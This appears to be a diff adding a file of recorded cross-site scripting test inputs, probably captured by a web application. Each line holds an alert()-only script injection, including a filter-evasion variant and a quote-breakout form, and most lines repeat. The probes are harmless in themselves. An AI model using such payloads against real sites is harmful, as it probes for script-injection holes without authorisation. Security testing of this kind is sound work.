@@ -1,0 +1,29 @@
+XSS Payload: ><scr<script>ipt>alert(217)</scr</script>ipt> , 
+XSS Payload: ><scr<script>ipt>alert(217)</scr</script>ipt> , 
+XSS Payload: ��<script>alert(203)</script> , 
+XSS Payload: ��<script>alert(203)</script> , 
+XSS Payload: <script>alert(216);</script> , 
+XSS Payload: <script>alert(216);</script> , 
+XSS Payload: ><scr<script>ipt>alert(217)</scr</script>ipt> , _7jx5Q6T
+XSS Payload: ><scr<script>ipt>alert(217)</scr</script>ipt> , _7jx5Q6T
+XSS Payload: ��<script>alert(203)</script> , _7jx5Q6T
+XSS Payload: ��<script>alert(203)</script> , _7jx5Q6T
+XSS Payload: <script>alert(216);</script> , _7jx5Q6T
+XSS Payload: <script>alert(216);</script> , _7jx5Q6T
+XSS Payload: ><scr<script>ipt>alert(217)</scr</script>ipt> , 
+XSS Payload: ><scr<script>ipt>alert(217)</scr</script>ipt> , 
+XSS Payload: ��<script>alert(203)</script> , 
+XSS Payload: ��<script>alert(203)</script> , 
+XSS Payload: <script>alert(216);</script> , 
+XSS Payload: <script>alert(216);</script> , 
+XSS Payload: ><scr<script>ipt>alert(217)</scr</script>ipt> , w6PQmKce
+XSS Payload: ><scr<script>ipt>alert(217)</scr</script>ipt> , w6PQmKce
+XSS Payload: ��<script>alert(203)</script> , w6PQmKce
+XSS Payload: ��<script>alert(203)</script> , w6PQmKce
+XSS Payload: <script>alert(216);</script> , w6PQmKce
+XSS Payload: <script>alert(216);</script> , w6PQmKce
+XSS Payload: ��<script>alert(203)</script> , 
+XSS Payload: ��<script>alert(203)</script> , 
+XSS Payload: "><script>alert(1)</script> , 123
+XSS Payload: <script>alert(4)</script> , <script>alert(4)</script>
+XSS Payload: <script>alert(4)</script> , <script>alert(4)</script>
